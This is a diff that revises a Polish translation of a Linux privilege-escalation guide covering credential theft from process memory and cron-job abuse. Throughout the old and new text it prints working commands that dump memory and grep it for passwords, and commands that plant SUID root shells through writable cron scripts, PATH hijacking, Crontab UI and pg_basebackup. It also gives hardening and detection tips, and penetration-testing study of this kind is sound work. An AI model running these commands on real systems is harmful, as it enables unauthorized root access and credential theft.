+Proces z tym samym UID, który na krótko odblokowuje sejf na hasła, może stanowić odrębną granicę ochrony danych uwierzytelniających. Jeśli śledzenie jest dozwolone, aktywny, zrzucalny proces może ujawnić hasło do sejfu poprzez wywołania systemowe związane z wprowadzaniem danych lub pamięć, mimo że zaszyfrowany plik sejfu pozostaje chroniony. `ptrace_scope=0` to tylko jeden z warunków: znaczenie mają również zgodność danych uwierzytelniających, możliwość zrzutu pamięci procesu docelowego, inne moduły zabezpieczeń Linuksa oraz czas życia procesu. Użycie wpisu z sejfu do zalogowania się jako root w systemie Unix wymaga osobnego sprawdzenia, czy dane uwierzytelniające są ponownie wykorzystywane. Rutynowe rozpoznanie powinno wskazywać zasady oraz ścieżki do potencjalnych procesów lub sejfów, a nie przechwytywać wprowadzanych danych ani wyświetlać sekretów. Zobacz [dokumentację Yama w jądrze](https://cdn.kernel.org/doc/html/latest/admin-guide/LSM/Yama.html) oraz [kontrole dostępu ptrace](https://man7.org/linux/man-pages/man2/ptrace.2.html).
 
 #### GDB
 
-Jeśli masz dostęp do pamięci usługi FTP (na przykład), możesz pobrać Heap i przeszukać go pod kątem jej poświadczeń.
+Jeśli masz dostęp do pamięci usługi FTP (na przykład), możesz pobrać stertę i przeszukać ją pod kątem danych uwierzytelniających.
 
 ```bash
 gdb -p <FTP_PROCESS_PID>
@@ -348,7 +348,7 @@ gdb -p <FTP_PROCESS_PID>
 strings /tmp/mem_ftp #User and password
 ```
 
-#### Skrypt GDB
+#### <span class="translation-source-anchor" id="gdb-script"></span>Skrypt GDB
 
 ```bash:dump-memory.sh
 #!/bin/bash
@@ -361,9 +361,9 @@ grep rw-p /proc/$1/maps \
 done
 ```
 
-#### /proc/$pid/maps & /proc/$pid/mem
+#### <span class="translation-source-anchor" id="procpidmaps--procpidmem"></span>/proc/$pid/maps i /proc/$pid/mem
 
-Dla danego identyfikatora procesu **maps pokazuje, jak pamięć jest mapowana w przestrzeni adresowej wirtualnej tego procesu**; pokazuje również **uprawnienia każdego zmapowanego regionu**. Pseudo-plik **mem udostępnia samą pamięć procesu**. Z pliku **maps** wiemy, które **regiony pamięci są czytelne** i jakie mają przesunięcia. Korzystamy z tych informacji, aby **przejść do odpowiednich miejsc w pliku mem i zrzucić wszystkie czytelne regiony** do pliku.
+Dla danego identyfikatora procesu **maps pokazuje sposób odwzorowania pamięci w wirtualnej przestrzeni adresowej tego procesu** ; pokazuje również **uprawnienia każdego odwzorowanego obszaru**. Pseudo-plik **mem** **udostępnia samą pamięć procesu**. Z pliku **maps** wiemy, które **obszary pamięci są czytelne** , oraz znamy ich przesunięcia. Używamy tych informacji, aby **przejść do odpowiednich miejsc w pliku mem i zrzucić wszystkie czytelne obszary** do pliku.
 
 ```bash
 procdump()
@@ -380,16 +380,16 @@ procdump()
 
 #### /dev/mem
 
-`/dev/mem` zapewnia dostęp do **pamięci fizycznej** systemu, a nie do pamięci wirtualnej. Do przestrzeni adresowej wirtualnej jądra można uzyskać dostęp za pomocą /dev/kmem.\
-Zazwyczaj odczyt pliku `/dev/mem` jest dozwolony tylko dla **root** oraz grupy **kmem**.
+`/dev/mem` zapewnia dostęp do **fizycznej** pamięci systemu, a nie do pamięci wirtualnej. Do wirtualnej przestrzeni adresowej jądra można uzyskać dostęp za pomocą /dev/kmem.\
+Zazwyczaj `/dev/mem` może odczytywać tylko użytkownik **root** oraz grupa **kmem** .
 
 ```
 strings /dev/mem -n10 | grep -i PASS
 ```
 
-### ProcDump dla Linuxa
+### <span class="translation-source-anchor" id="procdump-for-linux"></span>ProcDump dla systemu Linux
 
-ProcDump to linuxowa reinterpretacja klasycznego narzędzia ProcDump z pakietu narzędzi Sysinternals dla Windows. Pobierz je ze strony [https://github.com/Sysinternals/ProcDump-for-Linux](https://github.com/Sysinternals/ProcDump-for-Linux)
+ProcDump to przeniesiona na system Linux wersja klasycznego narzędzia ProcDump z pakietu narzędzi Sysinternals dla systemu Windows. Pobierz ją z [https://github.com/Sysinternals/ProcDump-for-Linux](https://github.com/Sysinternals/ProcDump-for-Linux)
 
 ```
 procdump -p 1714
@@ -418,26 +418,26 @@ Press Ctrl-C to end monitoring without terminating the process.
 [20:21:00 - INFO]: Core dump 0 generated: ./sleep_time_2021-11-03_20:20:58.1714
 ```
 
-### Narzędzia
+### <span class="translation-source-anchor" id="tools"></span>Narzędzia
 
 Aby zrzucić pamięć procesu, możesz użyć:
 
 - [**https://github.com/Sysinternals/ProcDump-for-Linux**](https://github.com/Sysinternals/ProcDump-for-Linux)
-- [**https://github.com/hajzer/bash-memory-dump**](https://github.com/hajzer/bash-memory-dump) (root) - \_Możesz ręcznie usunąć wymagania dotyczące root i zrzucić pamięć procesu należącego do Ciebie
-- Skrypt A.5 z [**https://www.delaat.net/rp/2016-2017/p97/report.pdf**](https://www.delaat.net/rp/2016-2017/p97/report.pdf) (wymagany jest root)
+- [**https://github.com/hajzer/bash-memory-dump**](https://github.com/hajzer/bash-memory-dump) (root) - \_Możesz ręcznie usunąć wymóg uprawnień roota i zrzucić pamięć procesu, którego jesteś właścicielem
+- Skrypt A.5 z [**https://www.delaat.net/rp/2016-2017/p97/report.pdf**](https://www.delaat.net/rp/2016-2017/p97/report.pdf) (wymagane uprawnienia roota)
 
-### Dane uwierzytelniające z pamięci procesu
+### <span class="translation-source-anchor" id="credentials-from-process-memory"></span>Dane uwierzytelniające w pamięci procesu
 
-#### Przykład ręczny
+#### <span class="translation-source-anchor" id="manual-example"></span>Przykład ręczny
 
-Jeśli zauważysz, że proces uwierzytelniający jest uruchomiony:
+Jeśli okaże się, że proces uwierzytelniający jest uruchomiony:
 
 ```bash
 ps -ef | grep "authenticator"
 root      2027  2025  0 11:46 ?        00:00:00 authenticator
 ```
 
-Możesz zdumpować proces (zobacz wcześniejsze sekcje, aby znaleźć różne sposoby zrzucenia pamięci procesu) i wyszukać dane uwierzytelniające w pamięci:
+Możesz zrzucić pamięć procesu (zobacz wcześniejsze sekcje, aby poznać różne sposoby zrzucania pamięci procesu) i wyszukać w niej dane uwierzytelniające:
 
 ```bash
 ./dump-memory.sh 2027
@@ -446,18 +446,18 @@ strings *.dump | grep -i password
 
 #### mimipenguin
 
-Narzędzie [**https://github.com/huntergregal/mimipenguin**](https://github.com/huntergregal/mimipenguin) **wykrada dane uwierzytelniające w postaci jawnego tekstu z pamięci** oraz z niektórych **powszechnie znanych plików**. Do prawidłowego działania wymaga uprawnień roota.
+Narzędzie [**https://github.com/huntergregal/mimipenguin**](https://github.com/huntergregal/mimipenguin) **wykrada dane uwierzytelniające w postaci jawnego tekstu z pamięci** oraz z niektórych **znanych plików**. Do prawidłowego działania wymaga uprawnień roota.
 
-| Funkcja                                           | Nazwa procesu        |
+| Funkcja                                           | Nazwa procesu         |
 | ------------------------------------------------- | -------------------- |
-| Hasło GDM (pulpit Kali, pulpit Debiana)           | gdm-password         |
-| Gnome Keyring (pulpit Ubuntu, pulpit ArchLinux)   | gnome-keyring-daemon |
-| LightDM (pulpit Ubuntu)                           | lightdm              |
+| Hasło GDM (pulpit Kali, pulpit Debian)       | gdm-password         |
+| Brelok Gnome (pulpit Ubuntu, pulpit ArchLinux) | gnome-keyring-daemon |
+| LightDM (pulpit Ubuntu)                          | lightdm              |
 | VSFTPd (aktywne połączenia FTP)                   | vsftpd               |
-| Apache2 (aktywne sesje HTTP Basic Auth)           | apache2              |
-| OpenSSH (aktywne sesje SSH — użycie Sudo)         | sshd:                |
+| Apache2 (aktywne sesje HTTP Basic Auth)         | apache2              |
+| OpenSSH (aktywne sesje SSH – użycie sudo)        | sshd:                |
 
-#### Wyrażenia regularne wyszukiwania/[truffleproc](https://github.com/controlplaneio/truffleproc)
+#### <span class="translation-source-anchor" id="search-regexestruffleproc"></span>Wyrażenia regularne do wyszukiwania/[truffleproc](https://github.com/controlplaneio/truffleproc)
 
 ```bash
 # un truffleproc.sh against your current Bash shell (e.g. $$)
@@ -473,17 +473,17 @@ Reading symbols from /lib/x86_64-linux-gnu/librt.so.1...
 # results in /tmp/tmp.o6HV0Pl3fe/results.txt
 ```
 
-## Zaplanowane zadania/Cron
+## <span class="translation-source-anchor" id="scheduledcron-jobs"></span>Zaplanowane zadania/zadania cron
 
-### Crontab UI (alseambusher) działający jako root – eskalacja uprawnień przez scheduler dostępny przez WWW
+### <span class="translation-source-anchor" id="crontab-ui-alseambusher-running-as-root--web-based-scheduler-privesc"></span>Interfejs Crontab UI (alseambusher) uruchomiony jako root – eskalacja uprawnień przez harmonogram oparty na przeglądarce
 
-Jeśli panel „Crontab UI” (alseambusher/crontab-ui) działa jako root i jest dostępny tylko przez loopback, nadal możesz uzyskać do niego dostęp przez lokalne przekierowanie portów SSH i utworzyć uprzywilejowane zadanie, aby dokonać eskalacji.<sup>[[1]](#references)[[4]](#references)</sup>
+Jeśli internetowy panel „Crontab UI” (alseambusher/crontab-ui) działa jako root i nasłuchuje wyłącznie na interfejsie loopback, nadal można uzyskać do niego dostęp przez lokalne przekierowanie portu SSH i utworzyć uprzywilejowane zadanie, aby eskalować uprawnienia.<sup>[[1]](#references)[[4]](#references)</sup>
 
-Typowy przebieg
-- Wykryj port dostępny tylko przez loopback (np. 127.0.0.1:8000) i realm Basic-Auth za pomocą `ss -ntlp` / `curl -v localhost:8000`
+Typowy łańcuch
+- Wykryj port dostępny wyłącznie przez loopback (np. 127.0.0.1:8000) i obszar Basic Auth za pomocą `ss -ntlp` / `curl -v localhost:8000`
 - Znajdź dane uwierzytelniające w artefaktach operacyjnych:
   - Kopie zapasowe/skrypty zawierające `zip -P <password>`
-  - Jednostka systemd ujawniająca `Environment="BASIC_AUTH_USER=..."`, `Environment="BASIC_AUTH_PWD=..."`
+  - jednostka systemd ujawniająca `Environment="BASIC_AUTH_USER=..."`, `Environment="BASIC_AUTH_PWD=..."`
 - Utwórz tunel i zaloguj się:
 ```bash
 ssh -L 9001:localhost:8000 user@target
@@ -495,18 +495,18 @@ ssh -L 9001:localhost:8000 user@target
 # Command:
 cp /bin/bash /tmp/rootshell && chmod 6777 /tmp/rootshell
 ```
-- Użyj tego:
+- Użyj go:
 ```bash
 /tmp/rootshell -p   # root shell
 ```
 
-Hardening
-- Nie uruchamiaj Crontab UI jako root; użyj dedykowanego użytkownika i minimalnych uprawnień
-- Powiąż usługę z localhost i dodatkowo ogranicz dostęp za pomocą firewalla/VPN; nie używaj ponownie haseł
-- Unikaj umieszczania sekretów w plikach unit; używaj secret stores lub pliku EnvironmentFile dostępnego tylko dla root
-- Włącz audytowanie/logowanie uruchomień zadań na żądanie
+Zabezpieczenia
+- Nie uruchamiaj Crontab UI jako root; użyj dedykowanego użytkownika z minimalnymi uprawnieniami
+- Nasłuchuj na localhost i dodatkowo ogranicz dostęp za pomocą zapory sieciowej/VPN; nie używaj ponownie haseł
+- Unikaj umieszczania sekretów w plikach jednostek; korzystaj z magazynów sekretów lub pliku EnvironmentFile dostępnego tylko dla roota
+- Włącz audytowanie/rejestrowanie wykonań zadań uruchamianych na żądanie
 
-Sprawdź, czy jakieś zaplanowane zadanie jest podatne na atak. Być może uda Ci się wykorzystać skrypt uruchamiany przez root (podatność wildcard? Możesz modyfikować pliki używane przez root? Użyć symlinków? Utworzyć w katalogu używanym przez root określone pliki?).
+Sprawdź, czy któreś zaplanowane zadanie jest podatne na atak. Może da się wykorzystać skrypt uruchamiany przez roota (podatność związana z symbolami wieloznacznymi? Możliwość modyfikacji plików używanych przez roota? Użycie dowiązań symbolicznych? Utworzenie określonych plików w katalogu używanym przez roota?).
 
 ```bash
 crontab -l
@@ -514,22 +514,22 @@ ls -al /etc/cron* /etc/at*
 cat /etc/cron* /etc/at* /etc/anacrontab /var/spool/cron/crontabs/root 2>/dev/null | grep -v "^#"
 ```
 
-Jeśli używane jest `run-parts`, sprawdź, które nazwy zostaną faktycznie uruchomione:
+Jeśli używany jest `run-parts`, sprawdź, które nazwy zostaną rzeczywiście wykonane:
 
 ```bash
 run-parts --test /etc/cron.hourly
 run-parts --test /etc/cron.daily
 ```
 
-This pozwala uniknąć fałszywych alarmów. Katalog okresowy z prawem zapisu jest przydatny tylko wtedy, gdy nazwa pliku payloadu spełnia lokalne reguły `run-parts`.
+Pozwala to uniknąć fałszywych alarmów. Zapisywalny katalog zadań okresowych jest przydatny tylko wtedy, gdy nazwa pliku z ładunkiem spełnia lokalne reguły `run-parts`.
 
-### Ścieżka Cron
+### <span class="translation-source-anchor" id="cron-path"></span>Ścieżka crona
 
 Na przykład w pliku _/etc/crontab_ można znaleźć PATH: _PATH=**/home/user**:/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin_
 
-(_Zwróć uwagę, że użytkownik „user” ma prawo zapisu do /home/user_)
+(_Zwróć uwagę, że użytkownik „user” ma uprawnienia do zapisu w katalogu /home/user_)
 
-Jeśli w tym crontabie użytkownik root spróbuje wykonać polecenie lub skrypt bez ustawienia ścieżki, na przykład: _\* \* \* \* root overwrite.sh_\
+Jeśli użytkownik root próbuje w tym pliku crontab wykonać jakieś polecenie lub skrypt bez ustawiania ścieżki. Na przykład: _\* \* \* \* root overwrite.sh_\
 Wtedy możesz uzyskać powłokę roota, używając:
 
 ```bash
@@ -538,17 +538,17 @@ echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/overwrite.sh
 /tmp/bash -p #The effective uid and gid to be set to the real uid and gid
 ```
 
-### Cron używający skryptu z symbolem wieloznacznym (Wildcard Injection)
+### <span class="translation-source-anchor" id="cron-using-a-script-with-a-wildcard-wildcard-injection"></span>Cron: użycie skryptu z symbolem wieloznacznym (wstrzyknięcie przez symbol wieloznaczny)
 
-Jeśli skrypt uruchamiany przez root zawiera „**\***” w poleceniu, możesz to wykorzystać, aby wywołać nieoczekiwane skutki (np. privesc). Przykład:
+Jeśli skrypt wykonywany przez roota zawiera „**\***” wewnątrz polecenia, możesz to wykorzystać, aby wywołać nieoczekiwane skutki (np. eskalację uprawnień). Przykład:
 
 ```bash
 rsync -a *.sh rsync://host.back/src/rbd #You can create a file called "-e sh myscript.sh" so the script will execute our script
 ```
 
-**Jeśli przed wildcardem znajduje się ścieżka, na przykład** _**/some/path/\***_ **, nie jest on podatny (nawet** _**./\***_ **nie jest).**
+**Jeśli symbol wieloznaczny jest poprzedzony ścieżką, taką jak** _**/some/path/\***_ **, nie jest podatny na atak (nawet** _**./\***_ **też nie).**
 
-Przeczytaj poniższą stronę, aby poznać więcej sztuczek związanych z wykorzystaniem wildcardów:
+Więcej sposobów wykorzystania symboli wieloznacznych znajdziesz na następującej stronie:
 
 
 {{#ref}}
@@ -556,11 +556,11 @@ Przeczytaj poniższą stronę, aby poznać więcej sztuczek związanych z wykorz
 {{#endref}}
 
 
-### Bash arithmetic expansion injection w parserach logów cron
+### <span class="translation-source-anchor" id="bash-arithmetic-expansion-injection-in-cron-log-parsers"></span>Wstrzyknięcie w rozwijanie arytmetyczne Bash w parserach dzienników crona
 
-Bash może interpretować niezaufany tekst jako wyrażenie arytmetyczne. W niektórych kontekstach Bash indeks tablicy wewnątrz takiego wyrażenia może spowodować ewaluację podstawienia polecenia. Jeśli uprzywilejowany cron/parser umieści kontrolowany przez atakującego tekst logu w takim porównaniu arytmetycznym, podstawienie może zostać wykonane z uprawnieniami parsera.<sup>[[22]](#references)</sup> Zależy to od konkretnego wyrażenia Bash i jego wersji; sam ciąg `$(...)0` w rozwiniętej zmiennej nie jest wiarygodnym przykładem ponownej ewaluacji.
+Arytmetyka Basha może interpretować niezaufany tekst jako wyrażenie. W podatnych kontekstach Basha indeks tablicy wewnątrz takiego wyrażenia może spowodować wykonanie podstawienia polecenia. Jeśli uprzywilejowany cron/parser umieści kontrolowany przez atakującego tekst z dziennika w takim porównaniu arytmetycznym, podstawienie może zostać wykonane z tożsamością parsera.<sup>[[22]](#references)</sup> Zależy to od dokładnego wyrażenia Bash i jego wersji; samotny ciąg `$(...)0` w rozwiniętej zmiennej nie jest sam w sobie wiarygodnym dowodem ponownej ewaluacji.
 
-Dane wejściowe mogą również pochodzić z metadanych pliku lub innego pola odczytywanego z lokalizacji, do której użytkownik ma prawo zapisu. Na przykład uprzywilejowany skrypt czyszczący, który odczytuje tag `Producer` obrazu i porównuje go za pomocą `[[ "$producer" -eq "expected" ]]`, wykonuje porównanie arytmetyczne, mimo że zmienna jest ujęta w cudzysłów. Sprawdź, z jaką tożsamością uruchamiane jest zadanie, które pliki mogą dostarczyć tag, jakie przekształcenia są wykonywane przed porównaniem oraz jakie jest dokładne zachowanie Bash. W przypadku etykiet tekstowych używaj porównania ciągów znaków; w przypadku liczb przed wykonaniem operacji arytmetycznej sprawdź, czy dane wejściowe zawierają wyłącznie cyfry dziesiętne. Zobacz [zasady arytmetyki Bash](https://www.gnu.org/software/bash/manual/html_node/Shell-Arithmetic.html).
+Dane wejściowe mogą również pochodzić z metadanych pliku lub innego pola odczytywanego z lokalizacji zapisywalnej przez użytkownika. Na przykład uprzywilejowany skrypt czyszczący, który odczytuje tag obrazu `Producer` i porównuje go z wartością `[[ "$producer" -eq "expected" ]]`, wykonuje porównanie arytmetyczne, mimo że zmienna jest ujęta w cudzysłów. Ustal tożsamość, z jaką zaplanowano uruchomienie, pliki, z których może pochodzić tag, wszelkie przekształcenia wykonywane przed porównaniem oraz dokładne zachowanie Basha. W przypadku etykiet tekstowych używaj porównania ciągów; w przypadku liczb przed obliczeniami sprawdzaj, czy dane wejściowe zawierają wyłącznie cyfry dziesiętne. Zobacz [zasady arytmetyki Basha](https://www.gnu.org/software/bash/manual/html_node/Shell-Arithmetic.html).
 
 - Typowy podatny wzorzec:
   ```bash
@@ -572,18 +572,18 @@ Dane wejściowe mogą również pochodzić z metadanych pliku lub innego pola od
   done < /var/www/app/log/application.log
   ```
 
-- Bezpieczna lokalna sonda zachowania mechanizmu indeksowania tablic (bez uprzywilejowanego procesu ani zmian plików):
+- Bezpieczna lokalna sonda sprawdzająca działanie mechanizmu indeksu tablicy (bez procesu uprzywilejowanego i zmian plików):
   ```bash
   code='x[$(printf marker >&2)]'
   [[ 200 -eq "$code" ]]
   # Bash may print "marker" while evaluating the arithmetic operand.
   ```
 
-Prześledź rzeczywisty zaplanowany skrypt i literalną ścieżkę wejściową, którą otwiera. Nawet jeśli nie można zapisywać do samego pliku dziennika, użytkownik, który może zapisywać w jego katalogu nadrzędnym bez sticky bitu i przechodzić przez niego, może być w stanie podmienić wpis katalogowy; `namei -l` pomaga rozróżnić te uprawnienia. Inna zapisywalna ścieżka dziennika, nieczytelny scheduler albo parser, który nigdy nie interpretuje tego pola jako wyrażenia arytmetycznego Bash, nie potwierdzają tej ścieżki.
+Prześledź rzeczywisty zaplanowany skrypt oraz dosłowną ścieżkę wejściową pliku, który otwiera. Nawet jeśli sam plik dziennika nie jest zapisywalny, użytkownik, który może zapisywać w jego katalogu nadrzędnym z prawem przechodzenia przez niego i bez sticky bitu, może być w stanie podmienić wpis katalogowy; polecenie `namei -l` pomaga rozróżnić te uprawnienia. Inna zapisywalna ścieżka dziennika, niedostępny do odczytu harmonogram zadań lub parser, który nigdy nie interpretuje tego pola jako arytmetyki Basha, nie potwierdzają istnienia tej ścieżki ataku.
 
-### Nadpisywanie skryptu Cron i symlink
+### <span class="translation-source-anchor" id="cron-script-overwriting-and-symlink"></span>Nadpisywanie skryptu crona i dowiązanie symboliczne
 
-Jeśli **możesz zmodyfikować skrypt Cron** wykonywany przez roota, możesz bardzo łatwo uzyskać shell:
+Jeśli **możesz modyfikować skrypt cron** uruchamiany przez roota, możesz bardzo łatwo uzyskać powłokę:
 
 ```bash
 echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > </PATH/CRON/SCRIPT>
@@ -591,55 +591,55 @@ echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > </PATH/CRON/SCRIPT>
 /tmp/bash -p
 ```
 
-Jeśli skrypt uruchamiany przez roota używa **katalogu, do którego masz pełny dostęp**, przydatne może być usunięcie tego katalogu i **utworzenie katalogu będącego symlinkiem do innego**, w którym znajduje się kontrolowany przez Ciebie skrypt.
+Jeśli skrypt uruchamiany przez roota używa **katalogu, do którego masz pełny dostęp**, być może przyda się usunąć ten katalog i **utworzyć dowiązanie symboliczne do innego katalogu** , w którym znajduje się kontrolowany przez ciebie skrypt
 
 ```bash
 ln -d -s </PATH/TO/POINT> </PATH/CREATE/FOLDER>
 ```
 
-### Walidacja dowiązań symbolicznych i bezpieczniejsza obsługa plików
+### <span class="translation-source-anchor" id="symlink-validation-and-safer-file-handling"></span>Weryfikacja dowiązań symbolicznych i bezpieczniejsza obsługa plików
 
-Podczas przeglądu uprzywilejowanych skryptów/binarnych, które odczytują lub zapisują pliki na podstawie ścieżki, sprawdź, jak obsługiwane są dowiązania:
+Podczas analizy uprzywilejowanych skryptów lub plików binarnych, które odczytują lub zapisują pliki według ścieżki, sprawdź, jak obsługiwane są dowiązania:
 
 - `stat()` podąża za dowiązaniem symbolicznym i zwraca metadane celu.
 - `lstat()` zwraca metadane samego dowiązania.
-- `readlink -f` i `namei -l` pomagają ustalić końcowy cel i pokazują uprawnienia każdego składnika ścieżki.
+- `readlink -f` i `namei -l` pomagają ustalić ostateczny cel oraz wyświetlają uprawnienia każdego elementu ścieżki.
 
 ```bash
 readlink -f /path/to/link
 namei -l /path/to/link
 ```
 
-Dla obrońców i deweloperów bezpieczniejsze wzorce chroniące przed sztuczkami z symlinkami obejmują:
+Bezpieczniejsze wzorce ochrony przed sztuczkami z dowiązaniami symbolicznymi dla osób odpowiedzialnych za obronę i programistów obejmują:
 
-- `O_EXCL` z `O_CREAT`: niepowodzenie, jeśli ścieżka już istnieje (blokuje wcześniej utworzone przez atakującego linki/pliki).
-- `openat()`: działanie względem deskryptora pliku zaufanego katalogu.
-- `mkstemp()`: atomowe tworzenie plików tymczasowych z bezpiecznymi uprawnieniami.
+- `O_EXCL` z `O_CREAT`: przerwij, jeśli ścieżka już istnieje (blokuje dowiązania lub pliki utworzone wcześniej przez atakującego).
+- `openat()`: wykonuj operacje względem zaufanego deskryptora pliku katalogu.
+- `mkstemp()`: atomowo twórz pliki tymczasowe z bezpiecznymi uprawnieniami.
 
-### Niestandardowe podpisywane binaria cron z zapisywalnymi payloadami
-Zwykły użytkownik, który może zapisywać dokładnie to binarium, które uruchamia zadanie cron roota, może przekroczyć granicę uprawnień, ale niestandardowe sprawdzanie podpisu może odrzucić niepodpisany zamiennik. W udokumentowanym przypadku plik ELF należący do roota miał tryb `0760`, co pozwalało członkowi jego grupy na zapis, a właścicielowi root na wykonanie. Widoczny ślad procesów pokazał, że `objcopy` wyodrębniało `.text_sig` przed uruchomieniem binarium przez zadanie cron; pełny skrypt weryfikujący nie był dostępny do odczytu.<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="custom-signed-cron-binaries-with-writable-payloads"></span>Niestandardowe, podpisane pliki binarne cron z zapisywalnym ładunkiem
+Zwykły użytkownik, który może zapisywać dokładnie ten plik binarny, który uruchamia zadanie cron roota, może przekroczyć granicę uprawnień, ale niestandardowa kontrola podpisu może odrzucić niepodpisany zamiennik. W udokumentowanym przypadku plik ELF należący do roota miał tryb `0760`, co pozwalało członkowi jego grupy na zapis, a właścicielowi będącemu rootem na jego uruchamianie. Widoczny ślad procesów pokazał, że `objcopy` wyodrębniał `.text_sig` przed uruchomieniem pliku binarnego przez zadanie; pełny skrypt weryfikujący nie był dostępny do odczytu.<sup>[[2]](#references)</sup>
 
-Działający zamiennik został podpisany przy użyciu leaked prywatnego materiału do podpisywania i podpisującego ELF. Jego [dokumentacja formatu](https://github.com/NUAA-WatchDog/linux-elf-binary-signer) opisuje sekcję podpisu wyprowadzoną z `.text` pliku wykonywalnego. Samo dodanie certyfikatu lub pasującego ciągu do `.text_sig` nie zostało wykazane jako wystarczające do przejścia niewidocznej weryfikacji. Zanim uznasz, że zapisywalne podpisane binarium można wykorzystać, sprawdź faktycznie zaplanowaną ścieżkę, efektywne uprawnienia zapisu, uruchomienie przez roota oraz zasady weryfikatora. Sama sekcja `.text_sig` jest jedynie wskazówką do analizy.
+Użyty zamiennik został podpisany wykradzionym prywatnym materiałem do podpisywania za pomocą narzędzia do podpisywania plików ELF. Dokumentacja [formatu](https://github.com/NUAA-WatchDog/linux-elf-binary-signer) opisuje sekcję podpisu utworzoną na podstawie sekcji `.text` pliku wykonywalnego. Nie wykazano, że samo dodanie certyfikatu lub pasującego ciągu do `.text_sig` spełnia wymagania niewidocznego weryfikatora. Zanim uznasz, że zapisywalny, podpisany plik binarny można wykorzystać do ataku, sprawdź faktyczną zaplanowaną ścieżkę, efektywne uprawnienia do zapisu, uruchomienie przez roota i zasady weryfikatora. Sama sekcja `.text_sig` jest jedynie wskazówką przy analizie.
 
-### Często uruchamiane zadania cron
+### <span class="translation-source-anchor" id="frequent-cron-jobs"></span>Często uruchamiane zadania cron
 
-Możesz monitorować procesy, aby wyszukać te, które są uruchamiane co 1, 2 lub 5 minut. Być może uda ci się to wykorzystać do eskalacji uprawnień.
+Możesz monitorować procesy, aby znaleźć te uruchamiane co 1, 2 lub 5 minut. Być może uda ci się to wykorzystać do eskalacji uprawnień.
 
-Na przykład, aby **monitorować co 0,1 s przez 1 minutę**, **posortować według najmniej często wykonywanych poleceń** i usunąć polecenia, które wykonano najczęściej, możesz użyć:
+Na przykład, aby **monitorować co 0,1 s przez 1 minutę**, **sortować według najmniejszej liczby uruchomień** i usuwać najczęściej uruchamiane polecenia, możesz wykonać:
 
 ```bash
 for i in $(seq 1 610); do ps -e --format cmd >> /tmp/monprocs.tmp; sleep 0.1; done; sort /tmp/monprocs.tmp | uniq -c | grep -v "\[" | sed '/^.\{200\}./d' | sort | grep -E -v "\s*[6-9][0-9][0-9]|\s*[0-9][0-9][0-9][0-9]"; rm /tmp/monprocs.tmp;
 ```
 
-**Możesz też użyć** [**pspy**](https://github.com/DominicBreuker/pspy/releases) (będzie monitorować i wyświetlać każdy uruchamiany proces).
+**Możesz też użyć** [**pspy**](https://github.com/DominicBreuker/pspy/releases) (będzie monitorować i wyświetlać każdy uruchomiony proces).
 
-### Kopie zapasowe roota zachowujące ustawione przez atakującego bity uprawnień (pg_basebackup)
+### <span class="translation-source-anchor" id="root-backups-that-preserve-attacker-set-mode-bits-pg_basebackup"></span>Kopie zapasowe wykonywane jako root, które zachowują bity trybu ustawione przez atakującego (pg_basebackup)
 
-Jeśli zadanie cron uruchamiane jako root wywołuje `pg_basebackup` (lub dowolne rekurencyjne kopiowanie) dla katalogu bazy danych, do którego możesz zapisywać, możesz umieścić w nim **plik binarny SUID/SGID**, który zostanie skopiowany ponownie jako **root:root**, z zachowaniem tych samych bitów uprawnień w lokalizacji kopii zapasowej.<sup>[[26]](#references)</sup>
+Jeśli zadanie cron uruchamiane jako root opakowuje `pg_basebackup` (lub dowolne kopiowanie rekurencyjne) dla katalogu bazy danych, do którego możesz zapisywać, możesz umieścić w nim **plik binarny SUID/SGID** , który zostanie skopiowany ponownie jako **root:root** z tymi samymi bitami trybu do katalogu kopii zapasowej.<sup>[[26]](#references)</sup>
 
-Typowy przebieg wykrywania (jako użytkownik DB o niskich uprawnieniach):
+Typowy przebieg wykrywania (jako użytkownik bazy danych z niskimi uprawnieniami):
 - Użyj `pspy`, aby wykryć zadanie cron roota wywołujące co minutę coś w rodzaju `/usr/lib/postgresql/14/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/`.
-- Potwierdź, że możesz zapisywać w źródłowym klastrze (np. `/var/lib/postgresql/14/main`), a katalog docelowy (`/opt/backups/current`) po wykonaniu zadania jest własnością roota.
+- Potwierdź, że możesz zapisywać w klastrze źródłowym (np. `/var/lib/postgresql/14/main`), a katalog docelowy (`/opt/backups/current`) po wykonaniu zadania należy do roota.
 
 Exploit:
 
@@ -654,17 +654,17 @@ ls -l /opt/backups/current/bash  # expect -rwsrwsrwx 1 root root ... bash
 /opt/backups/current/bash -p    # root shell without dropping privileges
 ```
 
-Działa to dlatego, że `pg_basebackup` zachowuje bity trybu plików podczas kopiowania klastra; gdy jest uruchamiany przez root, pliki docelowe dziedziczą **własność root + wybrane przez atakującego bity SUID/SGID**. Podatny jest każdy podobny uprzywilejowany mechanizm tworzenia kopii zapasowych lub kopiowania, który zachowuje uprawnienia i zapisuje pliki w lokalizacji, z której można je uruchomić.
+Działa to dlatego, że `pg_basebackup` zachowuje bity trybu plików podczas kopiowania klastra; gdy jest uruchamiany przez roota, pliki docelowe dziedziczą **własność roota + wybrane przez atakującego bity SUID/SGID**. Podatny jest każdy podobny uprzywilejowany mechanizm tworzenia kopii zapasowych lub kopiowania, który zachowuje uprawnienia i zapisuje w lokalizacji, z której można uruchamiać pliki.
 
-### Niewidoczne zadania cron
+### <span class="translation-source-anchor" id="invisible-cron-jobs"></span>Niewidoczne zadania cron
 
-Można utworzyć zadanie cron, **umieszczając znak powrotu karetki po komentarzu** (bez znaku nowej linii); zadanie cron będzie działać. Przykład (zwróć uwagę na znak powrotu karetki):
+Możliwe jest utworzenie zadania cron **z dodanym znakiem powrotu karetki po komentarzu** (bez znaku nowej linii), a zadanie cron będzie działać. Przykład (zwróć uwagę na znak powrotu karetki):
 
 ```bash
 #This is a comment inside a cron config file\r* * * * * echo "Surprise!"
 ```
 
-Aby wykryć tego rodzaju ukryty wpis, sprawdź pliki cron za pomocą narzędzi ujawniających znaki sterujące:
+Aby wykryć taki ukryty wpis, sprawdź pliki cron za pomocą narzędzi, które pokazują znaki sterujące:
 
 ```bash
 cat -A /etc/crontab
@@ -673,26 +673,26 @@ sed -n 'l' /etc/crontab /etc/cron.d/* 2>/dev/null
 xxd /etc/crontab | head
 ```
 
-## Usługi
+## <span class="translation-source-anchor" id="services"></span>Usługi
